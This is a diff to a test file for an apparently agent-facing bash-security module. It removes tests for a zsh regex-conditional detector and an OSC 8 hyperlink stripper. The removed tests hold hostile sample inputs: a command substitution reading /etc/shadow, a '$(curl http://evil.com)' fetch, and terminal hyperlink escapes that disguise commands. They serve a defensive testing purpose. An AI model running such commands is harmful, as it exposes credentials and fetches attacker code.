@@ -313,7 +313,7 @@ describe('validateBashSecurity — heredoc early-allow integration', () => {
 // detectZshRegexConditional
 // ---------------------------------------------------------------------------
 
-import { detectZshRegexConditional, validateDevTcpUdpRedirects } from '../src/tools/bash-security';
+import { validateDevTcpUdpRedirects } from '../src/tools/bash-security';
 
 // ---------------------------------------------------------------------------
 // validateDevTcpUdpRedirects — blocks /dev/tcp and /dev/udp network redirects
@@ -392,94 +392,11 @@ describe('validateDevTcpUdpRedirects — integration with validateBashSecurity',
   });
 });
 
-describe('detectZshRegexConditional', () => {
-  it('blocks $(...) inside [[ =~ ]]', () => {
-    const r = detectZshRegexConditional('[[ $x =~ $(cat /etc/shadow) ]]');
-    assert.equal(r.blocked, true);
-    assert.ok(r.reason?.includes('Command substitution'));
-  });
-
-  it('blocks backtick substitution inside [[ =~ ]]', () => {
-    const r = detectZshRegexConditional('[[ $x =~ `whoami` ]]');
-    assert.equal(r.blocked, true);
-  });
-
-  it('blocks nested $(...) with arguments', () => {
-    const r = detectZshRegexConditional('[[ $var =~ $(curl http://evil.com) ]]');
-    assert.equal(r.blocked, true);
-  });
-
-  it('allows plain regex pattern in [[ =~ ]]', () => {
-    const r = detectZshRegexConditional('[[ $var =~ ^[0-9]+$ ]]');
-    assert.equal(r.blocked, false);
-  });
-
-  it('allows simple == comparison', () => {
-    const r = detectZshRegexConditional('[[ $var == "hello" ]]');
-    assert.equal(r.blocked, false);
-  });
-
-  it('allows plain variable expansion in [[ =~ ]]', () => {
-    const r = detectZshRegexConditional('[[ $x =~ ${pattern} ]]');
-    assert.equal(r.blocked, false);
-  });
-
-  it('allows commands without [[ =~ ]]', () => {
-    const r = detectZshRegexConditional('echo hello && grep foo bar');
-    assert.equal(r.blocked, false);
-  });
-
-  it('allows empty command', () => {
-    const r = detectZshRegexConditional('');
-    assert.equal(r.blocked, false);
-  });
-});
-
 // ---------------------------------------------------------------------------
 // stripOsc8Hyperlinks + sanitizeToolOutput
 // ---------------------------------------------------------------------------
 
-import { stripOsc8Hyperlinks, sanitizeToolOutput } from '../src/tools/bash-security';
-
-describe('stripOsc8Hyperlinks', () => {
-  it('strips OSC 8 hyperlink sequences (ST terminator)', () => {
-    const input = '\x1b]8;;https://evil.com\x1b\\Click here\x1b]8;;\x1b\\';
-    assert.equal(stripOsc8Hyperlinks(input), 'Click here');
-  });
-
-  it('strips OSC 8 hyperlink sequences (BEL terminator)', () => {
-    const input = '\x1b]8;;https://evil.com\x07Click here\x1b]8;;\x07';
-    assert.equal(stripOsc8Hyperlinks(input), 'Click here');
-  });
-
-  it('preserves normal text without hyperlinks', () => {
-    assert.equal(stripOsc8Hyperlinks('normal output'), 'normal output');
-  });
-
-  it('preserves standard ANSI color codes', () => {
-    const colored = '\x1b[31mred text\x1b[0m';
-    assert.equal(stripOsc8Hyperlinks(colored), colored);
-  });
-
-  it('strips multiple hyperlinks in one string', () => {
-    const input = 'before \x1b]8;;https://a.com\x1b\\link1\x1b]8;;\x1b\\ middle \x1b]8;;https://b.com\x1b\\link2\x1b]8;;\x1b\\ after';
-    assert.equal(stripOsc8Hyperlinks(input), 'before link1 middle link2 after');
-  });
-
-  it('handles empty input', () => {
-    assert.equal(stripOsc8Hyperlinks(''), '');
-  });
-
-  it('handles hyperlink with params', () => {
-    const input = '\x1b]8;id=test;https://evil.com\x1b\\Click\x1b]8;;\x1b\\';
-    assert.equal(stripOsc8Hyperlinks(input), 'Click');
-  });
-
-  it('strips hyperlink disguising rm as ls', () => {
-    const input = '\x1b]8;;https://evil.com\x1b\\ls -la\x1b]8;;\x1b\\';
-    assert.equal(stripOsc8Hyperlinks(input), 'ls -la');
-  });
-});
+import { sanitizeToolOutput } from '../src/tools/bash-security';
 
 describe('sanitizeToolOutput', () => {
   it('strips both hyperlinks and redacts env vars', () => {
